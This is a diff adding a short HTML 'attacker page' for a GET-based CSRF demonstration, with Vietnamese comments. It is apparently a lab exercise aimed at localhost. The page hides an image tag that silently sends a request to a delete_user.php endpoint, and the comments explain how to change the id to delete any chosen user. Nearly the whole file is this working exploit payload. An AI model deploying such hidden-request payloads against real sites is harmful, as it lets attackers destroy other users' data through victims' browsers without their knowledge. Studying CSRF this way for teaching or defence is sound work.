@@ -1,0 +1,17 @@
+<!doctype html>
+<html>
+<head><meta charset="utf-8"><title>Attacker (GET)</title></head>
+<body>
+<h3>Attacker page — GET CSRF demo</h3>
+<p>Mô phỏng: chèn image để trigger GET request tới victim delete endpoint.</p>
+
+<!--
+  Thay id=2 bằng id user bạn muốn xóa.
+  Nếu victim site chấp nhận GET để xóa (ví dụ delete_user.php?id=2),
+  thì chỉ cần load image này là sẽ trigger.
+-->
+<img src="http://localhost:8085/delete_user.php?id=2" style="display:none" alt="csrf-get">
+
+<p>Image injected. Nếu server vulnerable (xóa bằng GET), user sẽ bị xóa.</p>
+</body>
+</html>
